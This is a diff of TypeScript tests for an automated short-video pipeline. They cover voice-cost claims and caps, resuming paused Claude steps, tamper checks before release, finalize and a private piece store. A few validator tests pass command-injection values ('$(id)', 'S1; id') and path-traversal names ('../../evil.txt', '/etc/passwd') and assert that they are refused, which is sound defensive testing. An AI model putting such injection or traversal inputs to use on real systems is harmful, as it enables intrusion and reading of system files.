+    const snap = () => { if (!existsSync(copyDir)) { cpSync(p.dir, copyDir, { recursive: true }); claims = new Set(w.claims); } };
+    const [name, at] = (EXTERNAL[step] ?? "").split("#");
+    const before0 = ({ gate: "trust", timing: "voice" } as Record<string, string>)[step];
+    if (before0) { await runJob(w, before0); snap(); }
+    else {
+      if (name.startsWith("flat-")) w.answer[name] = (_o, _t, n) => { if (n === Number(at ?? 0)) snap(); };
+      else w.tool[name] = () => snap();
+      await runJob(w);
+    }
+    const again = Piece.open(copyRoot, p.state.date, p.state.piece), w2 = world();
+    assert.equal(again.state.status, "making");
+    w2.piece = again;
+    w2.claims = claims;
+    beginRun(again);
+    await runJob(w2);
+    if (step === "voice") {
+      // it may already have been paid for, so it's never started again
+      assert.deepEqual([again.state.status, w2.counts.voice, w2.counts["flat-shots"]], ["skipped", undefined, undefined]);
+      assert.match(again.state.reason!, /may have been paid for/);
+      return;
+    }
+    assert.equal(w2.counts.voice, step === "script" ? 1 : undefined, "a finished voice is never bought again");
+    assert.equal(again.state.status, "ready", String(again.state.reason));
+    const before = steps.slice(0, steps.findIndex(s => s.name === step)).map(s => EXTERNAL[s.name]).filter(x => x && !x.includes("#") && x !== name);
+    // the one trust call left is the follow-up, which comes later
+    for (const x of before) assert.equal(w2.counts[x], x === "flat-trust" && step !== "lessons" ? 1 : undefined, `${x} ran again`);
+    assert.equal(again.state.starts[step], before0 ? 1 : 2, "the lost start still counts");
+  });
+}
+await test("voice: a failed, lost or re-run job never pays for the same voice twice", async () => {
+  // it failed, and then someone made the saved piece look unfinished
+  const w = world(), { p } = newPiece(w);
+  w.tool.voice = () => 5;
+  await runJob(w);
+  assert.deepEqual([p.state.status, w.counts.voice], ["skipped", 1]);
+  beginRun(p); await runJob(w);
+  assert.equal(w.counts.voice, 1, "a skipped piece never starts again");
+  p.state.status = "making"; w.tool = {}; await runJob(w);
+  assert.equal(w.counts.voice, 1, "and the claim blocks it too");
+  // a damaged voice file also never buys a new one
+  const b = world(), q = newPiece(b).p;
+  await runJob(b, "voice"); writeFileSync(q.path("narration.wav"), "damaged"); await runJob(b);
+  assert.deepEqual([q.state.status, b.counts.voice], ["skipped", 1]);
+  // if the claim can't be saved, nothing starts
+  const c = world(), r = newPiece(c).p;
+  c.deps.claimVoice = async () => { throw new Error("the store is down"); };
+  await runJob(c);
+  assert.deepEqual([r.state.status, c.counts.voice], ["skipped", undefined]);
+});
+// ---------- the voice's cost: never re-run after a stop, and never past the piece's limit (2026-12-07) ----------
+
+const voiceAt = (w: World) => w.voiceRecords.map(x => `${x.record.result}:${x.record.exit}:${x.record.cost_usd}`);
+for (const [code, why] of [[3, "no good takes"], [4, "the cost cap"], [5, "Gemini or its key"]] as const) {
+  await test(`voice: exit ${code} (${why}) is final, and nothing starts the voice again, even for new words`, async () => {
+    const w = world(), { p } = newPiece(w);
+    w.tool.voice = () => code;
+    await runJob(w);
+    assert.equal(p.state.status, "skipped");
+    assert.ok((p.state.reason ?? "").includes(`voice failed (exit ${code}: ${why})`), String(p.state.reason));
+    assert.deepEqual(voiceAt(w), ["started:0:0.25", `stopped:${code}:0.25`]);
+    // a re-run job (the watchdog's or a person's) with new words, sharing the private store: no voice is started
+    const again = world(); again.claims = w.claims; again.voiceRecords = w.voiceRecords; const q = newPiece(again).p;
+    again.answer["flat-writer"] = o => { o.scenes[7].text = "So stored fat can leave your body as a gas."; };
+    await runJob(again);
+    assert.deepEqual([q.state.status, again.counts.voice], ["skipped", undefined]);
+    assert.ok((q.state.reason ?? "").includes(`the voice stopped before (exit ${code}: ${why})`), String(q.state.reason));
+  });
+}
+await test("voice: other failures count at the full cap, and a finished run records its real cost", async () => {
+  const w = world(), { p } = newPiece(w);
+  w.tool.voice = () => 6;
+  await runJob(w);
+  assert.deepEqual([p.state.status, voiceAt(w)], ["skipped", ["started:0:0.25", "failed:6:0.25"]]);
+  const ok = world(); newPiece(ok); await runJob(ok);
+  assert.deepEqual(voiceAt(ok), ["started:0:0.25", `done:0:${VOICE_PAID}`]);
+  const r = (claim: string, result: string, cost: number) => ({ claim, result, exit: 0, cost_usd: cost, cap_usd: 0.25 }) as any;
+  assert.equal(store.voiceSpent([r("a", "started", 0.25), r("a", "done", 0.12)]), 0.25, "a run counts at its cap");
+  assert.equal(store.voiceSpent([r("a", "started", 0.25), r("a", "done", 0.12), r("b", "started", 0.25)]), 0.5, "a lost run counts at its cap");
+  assert.equal(store.voiceSpent([r("a", "started", 0.25), r("a", "done", 0.4)]), 0.4, "an overspend shows (probe G)");
+  assert.equal(store.voiceSpent([]), 0);
+});
+await test("voice: a second run that could pass the piece's limit is refused before anything is claimed or paid", async () => {
+  for (const [kind, spent, starts] of [["short", 0.26, false], ["short", 0.25, true], ["long", 1.51, false], ["long", 1.2, true]] as const) {
+    const w = world(), { p } = newPiece(w, { kind });
+    w.voiceRecords.push({ folder: store.voiceFolder(p.state), record: { claim: "older-run", result: "done", exit: 0, cost_usd: spent, cap_usd: settings.VOICE_COST[kind].job } });
+    await runJob(w);
+    assert.equal(w.counts.voice === 1, starts, `${kind} after $${spent}`);
+    if (!starts) { assert.match(p.state.reason ?? "", /could pass its \$(0\.50|3\.00) limit/); assert.equal(w.claims.size, 0, "nothing was claimed"); }
+  }
+  assert.deepEqual(settings.VOICE_COST, { short: { job: 0.25, piece: 0.5 }, long: { job: 1.5, piece: 3.0 } });
+});
+await test("voice: the one script fix may voice again within the limit, and lost runs that use the limit block another", async () => {
+  const w = world(), { p } = newPiece(w);
+  w.answer["flat-medical"] = first(o => fail(o, "script"));
+  w.answer["flat-writer"] = (o, _t, n) => { if (n > 0) o.scenes[3].text = "You see, your blood then carries the carbon there."; };
+  await runJob(w);
+  assert.equal(w.counts.voice, 2, String(p.state.reason));
+  assert.deepEqual(voiceAt(w), ["started:0:0.25", `done:0:${VOICE_PAID}`, "started:0:0.25", `done:0:${VOICE_PAID}`]);
+  assert.ok(store.voiceSpent(w.voiceRecords.map(x => x.record)) <= settings.VOICE_COST.short.piece);
+  const lost = world(), q = newPiece(lost).p;
+  for (const claim of ["one", "two"]) lost.voiceRecords.push({ folder: store.voiceFolder(q.state), record: { claim, result: "started", exit: 0, cost_usd: 0.25, cap_usd: 0.25 } });
+  await runJob(lost);
+  assert.deepEqual([q.state.status, lost.counts.voice], ["skipped", undefined]);
+});
+await test("S6: a run that reports more than its cap is recorded as reported, and then no second run fits", async () => {
+  const w = world(), { p } = newPiece(w);
+  w.tool.voice = q => { writeFileSync(q.path("voice/take/voice.json"), JSON.stringify({ cost_usd: 0.4, cap_usd: 0.25 })); };
+  w.answer["flat-medical"] = first(o => fail(o, "script"));
+  w.answer["flat-writer"] = (o, _t, n) => { if (n > 0) o.scenes[3].text = "You see, your blood then carries the carbon there."; };
+  await runJob(w);
+  assert.deepEqual(voiceAt(w), ["started:0:0.25", "done:0:0.4"]);
+  assert.ok(printed.some(x => /reported \$0\.4000, over its \$0\.25 cap/.test(x)), "the overspend was logged");
+  assert.equal(w.counts.voice, 1, "the fix round's voice didn't fit the piece's limit");
+  assert.match(p.state.reason ?? "", /could pass its \$0\.50 limit/);
+});
+await test("nit: without the locked Python environment the paid voice never starts, and nothing is claimed", async () => {
+  const keep = process.env.FLAT_VOICE_PYTHON;
+  delete process.env.FLAT_VOICE_PYTHON;
+  try {
+    const w = world(), { p } = newPiece(w);
+    await runJob(w);
+    assert.deepEqual([p.state.status, w.counts.voice, w.claims.size, w.voiceRecords.length], ["skipped", undefined, 0, 0]);
+    assert.match(p.state.reason ?? "", /locked Python environment/);
+  } finally { process.env.FLAT_VOICE_PYTHON = keep; }
+});
+await test("voice: the repo's watchdog only ever re-runs daily.yml, never the flat workflow", () => {
+  const text = readFileSync(join(REPO, "src/ops/watchdog.ts"), "utf8");
+  assert.ok(!/flat\.yml|flat-space|"flat"/.test(text), "the watchdog names the flat workflow");
+  const lists = [...text.matchAll(/"run", "list"[^\]]*\]/g)].map(m => m[0]);
+  assert.ok(lists.length > 0 && lists.every(l => l.includes('"--workflow", "daily.yml"')), "every run the watchdog looks at is daily.yml's");
+  for (const m of text.matchAll(/"workflow", "run", "([^"]+)"/g)) assert.ok(["daily.yml", "ops.yml"].includes(m[1]), m[1]);
+});
+await test("voice: only new spoken words need a new claim and a new voice", async () => {
+  const w = world(), { p } = newPiece(w);
+  await runJob(w, "voice");
+  const name = make.voiceClaim(p), edited = (fn: (x: any) => void) => { const old = readFileSync(p.path("draft.json")); edit("draft.json", fn)(p); const n = make.voiceClaim(p); writeFileSync(p.path("draft.json"), old); return n; };
+  assert.equal(edited(x => { x.title = "Another good title"; x.scenes[0].care = "urgent"; x.scenes[0].limits = ["Adults only."]; }), name);
+  assert.notEqual(edited(x => { x.scenes[0].text = "Where does fat go?"; }), name);
+  const fix = world(); newPiece(fix);
+  fix.answer["flat-medical"] = first(o => fail(o, "script"));
+  fix.answer["flat-writer"] = (o, _t, n) => { if (n > 0) o.scenes[1].limits = ["Amounts and speeds aren't compared."]; };
+  await runJob(fix);
+  assert.deepEqual([fix.piece!.state.status, fix.counts.voice, fix.counts.render, fix.counts["flat-fact-check"]], ["ready", 1, 2, 2], String(fix.piece!.state.reason));
+});
+await test("voice claims: only one run can win, and a lost reply, a second run or two at once never pay twice", async () => {
+  const { s } = newStore();
+  assert.deepEqual([await store.claimOnce(s, "real-x", "1-1"), await store.claimOnce(s, "real-x", "1-2"), await store.claimOnce(s, "real-y", "1-1")], [true, false, true]);
+  assert.equal((await s.list("claims/real-x/")).length, 1, "a refused run adds no claim");
+  const both = await Promise.all([store.claimOnce(s, "real-z", "1-1"), store.claimOnce(s, "real-z", "2-1")]);
+  assert.ok(both.filter(Boolean).length <= 1);
+  const lost = { ...s, put: async (k: string, d: Buffer) => { await s.put(k, d); throw new Error("no reply"); } };
+  await assert.rejects(store.claimOnce(lost, "real-w", "1-1"));
+  assert.equal(await store.claimOnce(s, "real-w", "1-2"), false);
+});
+await test("continues in the middle of the picture check without asking for the finished part again", async () => {
+  const w = world(), { p } = newPiece(w);
+  w.answer["flat-picture"] = (_o, _t, n) => { if (n === 1) throw new Pause("claude"); };
+  await runJob(w);
+  assert.deepEqual([p.state.status, p.state.reason], ["paused", "claude"]);
+  const w2 = world(); w2.piece = p;
+  beginRun(p);
+  // the fake inspector only knows the new call's faults, so this passes only if the first answer was kept
+  await runJob(w2);
+  assert.deepEqual([p.state.status, w2.counts["flat-picture"]], ["ready", 1], String(p.state.reason));
+});
+for (const name of ["flat-writer", "flat-fact-check", "flat-shots", "flat-post", "flat-medical", "flat-picture", "flat-copy", "flat-trust", "flat-predict", "flat-panel", "flat-review", "flat-visual", "flat-lessons"]) {
+  await test(`usage limit in ${name}: it stops cleanly, and the next run finishes`, async () => {
+    const w = world(), { p } = newPiece(w);
+    w.answer[name] = first(() => { throw new Pause("claude"); });
+    await runJob(w);
+    assert.deepEqual([p.state.status, p.state.reason, p.state.fixRound, p.state.rerun.length], ["paused", "claude", 0, 0]);
+    const calls = { ...w.counts };
+    await runJob(w);
+    assert.deepEqual(w.counts, calls, "nothing else runs in this job");
+    beginRun(p);
+    await runJob(w);
+    assert.equal(p.state.status, "ready", String(p.state.reason));
+  });
+}
+await test("time: a step doesn't start if the job has too little time left, or no stop time", async () => {
+  for (const deadline of [NOW + 5 * 60_000, 0, NaN]) {
+    const w = world(), { p } = newPiece(w);
+    w.deps.deadline = deadline;
+    await runJob(w);
+    assert.deepEqual([p.state.status, p.state.reason, w.tasks.length], ["paused", "time", 0], String(deadline));
+  }
+});
+await test("limits: too many starts, steps, runs or Claude calls skip the piece", async () => {
+  const w = world(), { p } = newPiece(w);
+  p.state.starts.script = LIMITS.starts; await runJob(w);
+  assert.match(p.state.reason!, /started too many times/);
+  const b = newPiece(w).p; b.state.total = LIMITS.steps; await runJob(w);
+  assert.equal(b.state.status, "skipped");
+  const c = newPiece(w).p; for (let i = 0; i < 9; i++) beginRun(c);
+  assert.deepEqual([c.state.status, c.state.reason], ["skipped", "too many runs"]);
+  beginRun(c); assert.equal(c.state.status, "skipped", "a skipped piece never starts again");
+  const e = newPiece(world()).p, counted = agents.countedAgent(async () => ({ out: {}, opened: [], searches: 0, tokens: { in: 1, out: 1 } }) as any, e, 2);
+  await counted(task()); await counted(task());
+  await assert.rejects(counted(task()), /all its Claude calls/);
+  assert.deepEqual([e.state.calls, e.state.tokens.in], [2, 2]);
+});
+await test("state: a damaged state file stops the piece, and never resets its counters", () => {
+  const { p, dir } = newPiece(world()), good = readFileSync(p.path("state.json"), "utf8");
+  const open = () => Piece.open(dir, p.state.date, p.state.piece);
+  open();
+  for (const bad of ["", "{", "{}", good.replace(`"id": "${p.state.id}"`, '"id": "S1-another"'), good.replace('"fixRound": 0', '"fixRound": -1'), good.replace('"total": 0', '"total": null'), good.replace(p.state.id, "S1-../../x"), good.replace('"mode": "real"', '"mode": "Real"'), good.replace('"piece": "S1"', '"piece": "S2"')]) {
+    assert.notEqual(bad, good); writeFileSync(p.path("state.json"), bad); assert.throws(open, Error, bad.slice(0, 40));
+  }
+  rmSync(p.path("state.json")); assert.throws(open);
+  for (const id of ["S1; id", "../S1", "$(id)", "S1\n"]) assert.throws(() => Piece.open(dir, p.state.date, id), /unsafe piece id/);
+  for (const date of ["../..", "2026-12-03\n", "$(id)"]) assert.throws(() => Piece.open(dir, date, "S1"), /bad content date/);
+});
+
+// ---------- 9. changes after the checks, release and finalize ----------
+
+async function readyPiece(o: Parameters<typeof newPiece>[1] = {}, low2 = true) {
+  const w = world(), { p, dir } = newPiece(w, o);
+  if (low2) w.scoreErrors = low;
+  await runJob(w);
+  return { w, p, dir };
+}
+const ready = await readyPiece();
+let copies = 0;
+/** A fresh copy of one finished piece, with its own fakes. */
+function copyReady() {
+  const dir = join(base, "ready", String(++copies)), w = world();
+  cpSync(ready.dir, dir, { recursive: true });
+  const p = Piece.open(dir, ready.p.state.date, ready.p.state.piece);
+  w.piece = p;
+  return { w, p };
+}
+await test("ready: an unchanged piece passes every check for its exact files", () => {
+  const { w, p } = copyReady();
+  assert.equal(p.state.status, "ready");
+  const r = checks.assertPassed(p, w.deps);
+  assert.deepEqual([r.video, r.cover, r.score, Object.keys(r.posts).length], [fileSha(p.path(p.video)), fileSha(p.path(p.cover)), "FAIL_SCORE_ONLY", 4]);
+});
+for (const [file, step] of Object.entries({ "script.json": "script", "narration.wav": "voice", "shots.json": "shots", "post.json": "post", "silent.mp4": "render", "mix.wav": "mix", video: "finish", cover: "cover", "technical.json": "technical", "check-picture.json": "picture", "score.json": "score" })) {
+  await test(`resume: if ${file} changes, ${step} isn't done any more`, () => {
+    const { w, p } = copyReady(), name = file === "video" ? p.video : file === "cover" ? p.cover : file;
+    assert.equal(nextStep(p, steps, w.deps), undefined);
+    // same meaning, different bytes, so only the saved hash can notice
+    writeFileSync(p.path(name), Buffer.concat([readFileSync(p.path(name)), Buffer.from(" ")]));
+    assert.equal(nextStep(p, steps, w.deps)?.step.name, step);
+  });
+}
+const tamper: Record<string, (p: PieceT, w: World) => void> = {
+  "the video": p => writeFileSync(p.path(p.video), "other"), "the cover": p => writeFileSync(p.path(p.cover), "other"), "a missing video": p => rmSync(p.path(p.video)),
+  "a word in a caption": p => edit("post.json", x => { x.social.facebook_caption += "!"; })(p), "the title": p => edit("post.json", x => { x.title = "Another good title"; })(p), "a tag": p => edit("post.json", x => { x.tags.push("x"); })(p), "the cover's shot": p => edit("post.json", x => { x.cover.shot = "a2"; })(p),
+  "a spoken word": p => edit("draft.json", x => { x.scenes[0].text += " Yes."; })(p), "a source": p => edit("facts.json", x => { x.out.claims[0].limits = "none"; })(p), "the timing": p => edit("timing.json", x => { x.scenes[0].end += 0.01; })(p),
+  "a platform's settings": (_p, w) => { const real2 = w.deps.posting.preview; w.deps.posting.preview = (i, c) => Object.fromEntries(Object.entries(real2(i, c)).map(([k, v]) => [k, { ...v, hash: `${v.hash}x` }])); },
+  "a missing check": p => rmSync(p.path("check-medical.json")), "a failed check": p => edit("check-trust.json", x => { x.result = "FAIL"; })(p), "a check with no result": p => edit("check-picture.json", x => { x.result = "NO_RESULT"; })(p), "a PASS that also says it failed": p => edit("check-copy.json", x => { x.failed = true; })(p), "a PASS that lists a problem": p => edit("check-copy.json", x => { x.problems = ["x"]; })(p),
+  "a check swapped for another": p => cpSync(p.path("check-medical.json"), p.path("check-trust.json")), "another video's technical check": p => edit("technical.json", x => { x.video = "0".repeat(64); })(p), "a failed technical check": p => edit("technical.json", x => { x.result = "FAIL"; })(p),
+  "another video's picture check": p => edit("check-picture.json", x => { x.subject.video = "0".repeat(64); })(p),
+  "a missing score": p => rmSync(p.path("score.json")), "another video's score": p => edit("score.json", x => { x.video = "0".repeat(64); })(p), "an odd score result": p => edit("score.json", x => { x.result = "FAIL"; })(p),
+  "a missing follow-up": p => rmSync(p.path("followup.json")), "a score changed after its follow-up": p => edit("score.json", x => { x.raised.push("new"); })(p),
+  "checks made while the posting check wasn't connected": p => { for (const n of ["medical", "copy", "trust"]) edit(`check-${n}.json`, x => { x.subject.connected = false; })(p); },
+};
+for (const [name, change] of Object.entries(tamper)) await test(`changed after the checks: ${name}`, () => { const { w, p } = copyReady(); change(p, w); assert.throws(() => checks.assertPassed(p, w.deps)); });
+
+const tz = config.audience.timezone, at = (date: string, i: number) => slotTime(date, config.schedule.short[i], tz).toISOString();
+const item = (id: string, date: string, slot: string, more: any = {}): any => ({ id: `${id}-x`, date, kind: "short", format: "flat-space", status: "ready", plan: { topic: "t" }, posts: [{ platform: "youtube", format: "short", slot, status: "pending" }], ...more });
+await test("slots: the first one at least 48 hours away that fits the daily amount and the spacing", () => {
+  const pick = (items: any[], now = NOW) => release.pickSlot("short", items, now, 48)?.[0].slot;
+  assert.equal(pick([]), at("2026-12-03", 0), "2026-12-01 02:00 in New York, so 08:00 two days later");
+  assert.equal(pick([], NOW + 8 * 3600_000), at("2026-12-03", 1), "a late piece takes the next slot");
+  assert.equal(pick([], NOW + 20 * 3600_000), at("2026-12-04", 0), "or the next day");
+  assert.equal(pick([item("S1", "2026-12-03", at("2026-12-03", 2))]), at("2026-12-04", 0), "one a day");
+  for (const status of ["held", "failed", "skipped"]) assert.equal(pick([item("S1", "2026-12-03", at("2026-12-03", 0), { posts: [{ platform: "youtube", slot: at("2026-12-03", 0), status }] })]), at("2026-12-03", 0), `a ${status} piece's slot can be used`);
+  assert.equal(pick([item("S1", "2026-12-03", at("2026-12-03", 0), { status: "held" })]), at("2026-12-03", 0));
+  setVideos({ ...videos, shortPerDay: 3 });
+  for (const status of ["pending", "scheduled", "published", "sending", "unclear"]) assert.equal(pick([item("S1", "2026-12-03", at("2026-12-03", 0), { posts: [{ platform: "youtube", slot: at("2026-12-03", 0), status }] })]), at("2026-12-03", 1), `${status} books its slot`);
+  assert.equal(pick([item("S1", "2026-12-03", new Date(Date.parse(at("2026-12-03", 0)) + 2 * 3600_000).toISOString())]), at("2026-12-03", 2), "both slots within 4 hours are too close");
+  assert.equal(pick([item("S1", "2026-12-03", "not a time")]), undefined, "an unreadable slot blocks everything");
+  const full = Array.from({ length: 12 }, (_, n) => [0, 1, 2].map(i => item(`S${i + 1}`, "x", at(`2026-12-${String(n + 1).padStart(2, "0")}`, i)))).flat();
+  assert.equal(pick(full), undefined, "a full schedule has no slot");
+  setVideos({ ...videos, shortPerDay: 0 }); assert.equal(pick([]), undefined);
+  setVideos(clone(videos));
+});
+
+function finalizeWorld(start: Record<string, string> = {}) {
+  const assets = { ...start }, log: string[] = [], archived: string[] = [];
+  const f: any = {
+    items: () => [], assetSha: async (_t: string, n: string) => assets[n],
+    upload: async (tag: string, files: string[]) => { for (const x of files) { const n = x.split(/[\\/]/).pop()!; assets[n] = fileSha(x); log.push(`${tag} ${n}`); } },
+    archive: async (_d: string, _i: string, dir: string) => { archived.push(...readdirSync(dir), ...readdirSync(join(dir, "final"))); log.push("archive"); return "b2://x"; },
+  };
+  return { f, assets, log, archived };
+}
+await test("finalize: uploads, archives and queues the exact files once, in that order", async () => {
+  const { w, p } = copyReady(), z = finalizeWorld(), sha = fileSha(p.path(p.video));
+  assert.equal(await release.finalizePiece(p, w.deps, z.f, "real"), undefined);
+  const id = p.state.id;
+  assert.deepEqual([...z.log, ...w.sent], [`content-2026-12-03 ${id}.mp4`, `content-2026-12-03 ${id}-cover.jpg`, "archive", "cover", "queue"]);
+  assert.equal(fileSha(p.path(p.video)), sha, "the file's bytes never change");
+  assert.deepEqual(z.archived.sort(), [`${id}-cover.jpg`, `${id}.mp4`, "final", "item.json"].sort(), "only public files are archived");
+  const q = w.queued[0];
+  assert.deepEqual([q.status, q.format, q.approved_by, q.release.video, q.release.checks.copy.video, q.release.score.override, q.release.approved.by, q.release.item], ["ready", "flat-space", "automation", sha, sha, "2026-12-01", "automation", `2026-12-03/${id}`]);
+  assert.deepEqual([...new Set(q.posts.map((x: any) => x.slot))], [at("2026-12-03", 0)]);
+  for (const c of [...Object.values(CANARY), root, base, "look/", "narration"]) assert.ok(!JSON.stringify(q).includes(c), c);
+  assert.deepEqual(Object.keys(q.release).sort(), ["approved", "checks", "cover", "item", "posts", "score", "video"]);
+  assert.equal(p.state.status, "queued");
+  await release.finalizePiece(p, w.deps, z.f, "real");
+  assert.deepEqual([w.sent.length, z.log.length], [2, 3], "a second run does nothing");
+});
+await test("finalize: a stop after the upload or after the queue save never sends or books anything twice", async () => {
+  const a = copyReady(), z = finalizeWorld();
+  a.w.deps.posting.queue = async () => { throw new Error("lost"); };
+  await assert.rejects(release.finalizePiece(a.p, a.w.deps, z.f, "real"), /lost/);
+  assert.equal(a.p.state.status, "ready");
+  a.w.deps.posting.queue = async i => { a.w.queued.push(i); return "queued"; };
+  await release.finalizePiece(a.p, a.w.deps, z.f, "real");
+  assert.equal(z.log.filter(x => x.endsWith(".mp4")).length, 1, "a matching upload isn't sent again");
+  const b = copyReady(), y = finalizeWorld();
+  y.f.items = () => a.w.queued;
+  await release.finalizePiece(b.p, b.w.deps, y.f, "real");
+  assert.deepEqual([b.p.state.status, y.log, b.w.sent], ["queued", [], []]);
+  const c = copyReady(); y.f.items = () => [{ ...a.w.queued[0], release: { video: "x" } }];
+  await assert.rejects(release.finalizePiece(c.p, c.w.deps, y.f, "real"), /already queued/);
+});
+await test("finalize: a test piece or a test job can never release anything", async () => {
+  const t = await readyPiece({ mode: "test" });
+  assert.equal(t.p.state.status, "made");
+  for (const status of ["made", "ready"] as const) for (const job of ["real", "test", undefined]) {
+    t.p.state.status = status; const z = finalizeWorld();
+    await assert.rejects(release.finalizePiece(t.p, t.w.deps, z.f, job), /test run/);
+    assert.deepEqual([z.log, t.w.sent], [[], []]);
+  }
+  for (const job of ["test", "REAL", "", undefined]) { const { w, p } = copyReady(), z = finalizeWorld(); await assert.rejects(release.finalizePiece(p, w.deps, z.f, job), /test run/); assert.deepEqual([z.log, w.sent], [[], []]); }
+  assert.deepEqual(["real", "test", "REAL", "", undefined].map(cli.modeOf), ["real", "test", "test", "test", "test"]);
+});
+await test("finalize: the real posting check isn't connected yet, so it always blocks", async () => {
+  const { w, p } = copyReady(), z = finalizeWorld();
+  assert.equal(release.notConnected.connected, false);
+  assert.equal(cli.posting, release.notConnected);
+  await assert.rejects(release.finalizePiece(p, { ...w.deps, posting: release.notConnected }, z.f, "real"), /isn't connected/);
+  assert.throws(() => release.buildRelease(p, { ...w.deps, posting: { ...w.deps.posting, connected: false } }, {} as any, NOW), /isn't connected/);
+  assert.equal(release.notConnected.problems({} as any, {} as any).length, 1);
+  await assert.rejects(release.notConnected.queue({} as any, {})); await assert.rejects(release.notConnected.publishCover({} as any, ""));
+  assert.deepEqual([z.log, w.sent], [[], []]);
+  // a change to the text still changes the placeholder's hashes
+  const i = release.buildItem(p), h = (x: any) => JSON.stringify(Object.values(release.notConnected.preview(x, "c")).map(v => v.hash)), before = h(i);
+  i.package.social!.facebook_caption += "!";
+  assert.notEqual(h(i), before);
+});
+const refuse: Record<string, [(x: ReturnType<typeof copyReady>, z: ReturnType<typeof finalizeWorld>) => void, RegExp]> = {
+  "the posting check refuses it": [x => { x.w.deps.posting.problems = () => ["no"]; }, /refused it/], "the video changed": [x => writeFileSync(x.p.path(x.p.video), "other"), /other files/],
+  "a caption changed": [x => edit("post.json", y => { y.social.facebook_caption += "!"; })(x.p), /other files or words/], "it isn't ready": [x => { x.p.state.status = "skipped"; }, /isn't ready/], "it's still being made": [x => { x.p.state.status = "making"; }, /isn't ready/],
+  "a different file is already on the release": [(x, z) => { z.assets[`${x.p.state.id}.mp4`] = "other"; }, /nothing was replaced/], "the upload was damaged": [(_x, z) => { z.f.upload = async (_t: string, files: string[]) => { z.assets[files[0].split(/[\\/]/).pop()!] = "damaged"; }; }, /doesn't match/],
+  "the file changed during finalize": [(x, z) => { z.f.archive = async () => { writeFileSync(x.p.path(x.p.video), "other"); return "x"; }; }, /changed during finalize/],
+};
+for (const [name, [change, why]] of Object.entries(refuse)) await test(`finalize refuses when ${name}`, async () => {
+  const x = copyReady(), z = finalizeWorld(); change(x, z);
+  await assert.rejects(release.finalizePiece(x.p, x.w.deps, z.f, "real"), why);
+  assert.ok(!x.w.sent.includes("queue"));
+});
+await test("finalize: no free slot or a failed archive copy is reported", async () => {
+  const a = copyReady(), z = finalizeWorld(); setVideos({ ...videos, shortPerDay: 0 });
+  assert.match((await release.finalizePiece(a.p, a.w.deps, z.f, "real"))!, /no free slot/);
+  assert.deepEqual([a.p.state.status, z.log], ["ready", []]);
+  setVideos(clone(videos));
+  const b = copyReady(), y = finalizeWorld(); y.f.archive = async () => undefined;
+  assert.match((await release.finalizePiece(b.p, b.w.deps, y.f, "real"))!, /archive copy failed/);
+  assert.equal(b.p.state.status, "queued");
+});
+await test("finalize: no code uses the old finalizer, the Editor-in-Chief or a posting platform", () => {
+  for (const f of readdirSync(join(REPO, "src/flat")).filter(x => x.endsWith(".ts"))) {
+    const code = readFileSync(join(REPO, "src/flat", f), "utf8").split("\n").filter(l => /\bimport\b/.test(l)).join("\n");
+    assert.ok(!/publisher\.js|autoReview|review\/issues|meta\.js|tiktok\.js|postforme|threads\.js|uploadVideo/.test(code), f);
+  }
+});
+
+// ---------- 10. private store, planning and alerts ----------
+
+function newStore() { const dir = join(base, "stores", String(Math.random()).slice(2)); return { dir, s: store.folderStore(dir) }; }
+await test("store: a saved piece comes back the same, and only the newest complete save counts", async () => {
+  const { s, dir } = newStore(), { p } = copyReady(), back = join(base, "back");
+  p.write("silent.mp4.work-0a1b/frame.json", {}); p.write("voice/take/x.json", {}); p.write("voice/words/x.json", {});
+  await store.savePiece(s, p, "1-1", 1000);
+  const listed = Object.keys(JSON.parse((await s.get((await s.list("pieces/"))[0]))!.toString()).files);
+  assert.ok(listed.includes("state.json") && !listed.some(f => /^(look|voice)|work-/.test(f)), "raw frames, checker pictures and voice work aren't saved");
+  p.state.tokens.in = 777; p.save();
+  await store.savePiece(s, p, "1-2", 2000);
+  // a save that stopped before its list went up
+  await s.put("blobs/unfinished", Buffer.from("x"));
+  assert.equal(await store.restorePiece(s, back, "real", p.state.date, p.state.piece), true);
+  const q = Piece.open(back, p.state.date, p.state.piece);
+  assert.equal(q.state.tokens.in, 777);
+  checks.assertPassed(q, world().deps);
+  assert.equal(await store.restorePiece(s, join(base, "back2"), "test", p.state.date, p.state.piece), false, "tests and real pieces are separate");
+  assert.equal((await store.savedStates(s, "real", [p.state.date]))[0].id, p.state.id);
+  writeFileSync(join(dir, "blobs", fileSha(p.path(p.video))), "damaged");
+  await assert.rejects(store.restorePiece(s, back, "real", p.state.date, p.state.piece), /missing or damaged/);
+  assert.equal(Piece.open(back, p.state.date, p.state.piece).state.tokens.in, 777, "a failed restore leaves the folder as it was");
+});
+await test("store: the planner gets the newest five finished real videos' shots, newest last as the kit reads them, and a damaged one is never used", async () => {
+  const { s, dir } = newStore();
+  const save = async (date: string, status: string, mode: "real" | "test" = "real") => {
+    const p = Piece.create(join(base, "recent", `${date}-${status}-${mode}`), { date, piece: "S1", kind: "short", mode, topic: clone(topic) });
+    p.write("shots.json", { ...shots0(), look: date }); p.state.status = status as any; p.save();
+    await store.savePiece(s, p, "1-1");
+    return fileSha(p.path("shots.json"));
+  };
+  const days = ["2026-12-01", "2026-12-02", "2026-12-03", "2026-12-04", "2026-12-05", "2026-12-06", "2026-12-07"];
+  for (const d of days.slice(0, 5)) await save(d, "queued");
+  const last = await save("2026-12-06", "ready");
+  await save("2026-12-07", "skipped"); await save("2026-12-07", "made", "test");
+  assert.deepEqual((await store.recentShots(s, days)).map(x => x.look), ["2026-12-02", "2026-12-03", "2026-12-04", "2026-12-05", "2026-12-06"], "newest last: the kit compares with the end of the list");
+  writeFileSync(join(dir, "blobs", last), "damaged");
+  await assert.rejects(store.recentShots(s, days), /missing or damaged/);
+});
+await test("store: unsafe names are refused", async () => {
+  const { s } = newStore(), { p } = copyReady();
+  for (const k of ["../x", "a/../b", "/etc", "a//b", "a b", "A;x"]) await assert.rejects(async () => s.put(k, Buffer.from("")), /unsafe/, k);
+  for (const f of ["../../evil.txt", "/etc/passwd", "a/../../b"]) {
+    await s.put(`pieces/real/${p.state.date}/${p.state.piece}/9-x.json`, Buffer.from(JSON.stringify({ files: { [f]: "0".repeat(64) } })));
+    await assert.rejects(store.restorePiece(s, join(base, "evil"), "real", p.state.date, p.state.piece), /unsafe/);
+  }
+});
+await test("store: two jobs saving scores at once both keep theirs, and saving again adds nothing", async () => {
+  const { s } = newStore();
+  const other = await readyPiece({ kind: "long" }), one = copyReady().p;
+  await Promise.all([score.saveRecords(s, one, 1), score.saveRecords(s, other.p, 2), score.saveRecords(s, one, 3)]);
+  await score.saveRecords(s, one, 4);
